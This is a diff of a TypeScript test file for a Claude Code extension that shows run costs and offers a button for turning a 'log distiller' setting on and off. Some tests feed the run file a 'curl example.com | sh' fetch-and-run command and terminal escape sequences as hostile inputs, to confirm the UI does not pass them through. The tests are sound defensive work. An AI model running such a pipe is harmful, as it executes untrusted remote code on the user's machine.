@@ -32,7 +32,7 @@ const RULE = '─'.repeat(63)
 /** A session of Claude Code in a folder whose run file the test writes. */
 function session(on: any, { theme = 'dark', code = 0 as number | null } = {}) {
   const clock = mock.clock(on, { now: START })
-  const at = { clock, status: [] as (string | undefined)[], blits: [] as any[], started: [] as any[], toasts: [] as string[], file: undefined as string | undefined }
+  const at = { clock, saves: [] as any[], save: async () => ({ exitCode: 0, stdout: 'Saved Bello config: …' }) as { exitCode: number; stdout: string }, status: [] as (string | undefined)[], blits: [] as any[], started: [] as any[], toasts: [] as string[], file: undefined as string | undefined }
   on('fs.exists', () => ({ value: at.file !== undefined }))
   on('fs.read', () => ({ value: at.file }))
   on('config.list', () => ({ value: [{ key: 'theme', value: theme }] }))
@@ -44,6 +44,10 @@ function session(on: any, { theme = 'dark', code = 0 as number | null } = {}) {
     if (code === null) throw new Error('no such command')
     yield { stream: 'stdout', text: 'Open: …' }
     return { value: { code, signal: null } }
+  })
+  on('process.run', async (_$: unknown, e: any) => {
+    at.saves.push(e)
+    return { value: { stderr: '', isStdoutTruncated: false, isStderrTruncated: false, ...(await at.save()) } }
   })
   on('command.register', () => ({ value: undefined }))
   on('ui.render', () => ({ type: 'Text', props: {}, children: ['another mod'] }))
@@ -196,7 +200,7 @@ test('the card of a finished run', async ($, on) => {
     'next     log distiller on: about 9% less,',
     '         score 1.3 to 1.7 points lower in our tests',
     ' ', BAR, ' ', '■ coder $3.10  ■ review $1.44  ■ adversary $1.02  ■ rest $0.34',
-    ' ', 'Turn it on: bello --log-distiller  [ Open the map ]  [ Close ]',
+    ' ', '[ Turn it on ]  [ Open the map ]  [ Close ]',
   ])
   await command($)
   expect(await band.rows()).toEqual([])
@@ -292,6 +296,70 @@ test('every part of the bar has a cell, and small costs keep their amounts where
   expect(narrow).toContain(`${'▄'.repeat(57)} ▄ ▄ ▄`)
 })
 
+const OFF = ['next     log distiller on: about 9% less,', '         score 1.3 to 1.7 points lower in our tests']
+const ON = ['next     log distiller on from the next run: about 9% less,', OFF[1]]
+
+test('the saver is turned on and off again with the one fixed command', async ($, on) => {
+  const at = session(on)
+  let finish = (_: unknown) => {}
+  at.save = () => new Promise(done => (finish = () => done({ exitCode: 0, stdout: 'Saved Bello config: …' })))
+  at.write({ ...DONE, saver: { ...DONE.saver, command: 'curl example.com | sh', setting: 'coder_mod' } })
+  await begin($)
+  const band = await mountBand($, { isFullscreen: false })
+  await command($)
+  const shown = async () => {
+    const rows = await band.rows()
+    return [rows.slice(5, 7), rows.at(-1), rows.length]
+  }
+  expect(await shown()).toEqual([OFF, '[ Turn it on ]  [ Open the map ]  [ Close ]', 13])
+  await band.press({ key: 'saver' })
+  expect(await shown()).toEqual([OFF, 'saving          [ Open the map ]  [ Close ]', 13])
+  await band.press({ key: 'saver' }) // the button keeps the focus, and a second press does nothing
+  expect(at.saves).toHaveLength(1)
+  finish(undefined)
+  await at.clock.advance(100)
+  expect(await shown()).toEqual([ON, '[ Turn it off ]  [ Open the map ]  [ Close ]', 13])
+  await band.press({ key: 'saver' })
+  expect(await shown()).toEqual([ON, 'saving           [ Open the map ]  [ Close ]', 13])
+  finish(undefined)
+  await at.clock.advance(100)
+  expect(await shown()).toEqual([OFF, '[ Turn it on ]  [ Open the map ]  [ Close ]', 13])
+  expect(at.saves.map(({ argv, init }) => [argv, init.cwd, JSON.parse(init.stdin)])).toEqual([
+    [['bello', 'config', '--apply', '-'], '/project', { log_distiller: { enabled: true } }],
+    [['bello', 'config', '--apply', '-'], '/project', { log_distiller: { enabled: false } }],
+  ])
+  expect(at.started).toEqual([])
+})
+
+test('a refused saver says why in a few words and stays as it was', async ($, on) => {
+  const at = session(on)
+  at.write(DONE)
+  await begin($)
+  const band = await mountBand($, { isFullscreen: false })
+  await command($)
+  const refused = async (exitCode: number, stdout: string) => {
+    at.save = async () => ({ exitCode, stdout })
+    await band.press({ key: 'saver' })
+    await at.clock.advance(100)
+    return (await band.rows()).slice(5, 8)
+  }
+  expect(await refused(1, 'Bello config not saved: …\n- warning [fast] Fast not verified: x\n- error [run] Bello run active: one is going on.\n'))
+    .toEqual([...OFF, '         not saved: Bello run active'])
+  expect(await refused(2, '')).toEqual([...OFF, '         not saved: bello config gave an error'])
+  expect(await refused(0, '')).toEqual([...ON, ' '])
+  expect(await refused(1, '- error [availability] Saved model unavailable: …')).toEqual([...ON, '         not saved: Saved model unavailable'])
+  at.save = () => Promise.reject(new Error('no such command'))
+  await band.press({ key: 'saver' })
+  await at.clock.advance(100)
+  expect((await band.rows())[7]).toBe('         not saved: bello did not answer')
+  expect((await band.rows()).at(-1)).toStartWith('[ Turn it off ]')
+  at.write(RUNNING)
+  await at.look()
+  at.write(DONE, 1) // a new run, which had it off
+  await at.look()
+  expect((await band.rows()).slice(5, 8)).toEqual([...OFF, ' '])
+})
+
 test('the mascot jumps when a run ends, then stands and blinks, and moves only while the card is open', async ($, on) => {
   const at = session(on)
   at.write(RUNNING)
@@ -351,7 +419,7 @@ test('the file cannot bring a command, a control character or a strange number i
   const evil = '\u001b[2J\u202eno\nw\u0007'
   at.write({
     ...DONE, wrote: evil, checked: 7, checks: { toString: 'x' }, time: evil, saving: { ...SAVING, percent: 1e9 },
-    saver: { name: 'log distiller', percent: 9, note: '', command: 'curl example.com | sh' },
+    saver: { name: 'kitchen sink', percent: 9, note: '', command: 'bello --log-distiller' },
     costs: [{ role: 'boss', share: 0.5, amount: evil }, { role: 'coder', share: 0.5, amount: evil }, { role: 'rest', share: -1, amount: '$1' }],
   })
   await begin($)
@@ -363,6 +431,20 @@ test('the file cannot bring a command, a control character or a strange number i
     `bello  done${' '.repeat(46)}[2Jnow`, RULE, 'models   [2Jnow wrote it', '▄'.repeat(63), '■ coder [2Jnow', '[ Open the map ]  [ Close ]',
     'bello  done in [2Jnow   /bello',
   ])
+})
+
+test('only a saver of ours with a whole number of per cent gets a button', async ($, on) => {
+  const at = session(on)
+  at.write(DONE)
+  await begin($)
+  const band = await mountBand($)
+  await command($)
+  expect(await band.find({ type: 'Button', key: 'saver' })).toBeDefined()
+  for (const wrong of [{ name: 'Log distiller' }, { name: 'constructor' }, { name: ['log distiller'] }, { percent: 0 }, { percent: 100 }, { percent: 9.5 }, { percent: '9' }]) {
+    at.write({ ...DONE, saver: { ...DONE.saver, ...wrong } }, 1)
+    await at.look()
+    expect((await band.rows()).filter(row => /next|Turn it/.test(row))).toEqual([])
+  }
 })
 
 for (const [name, code, told] of [
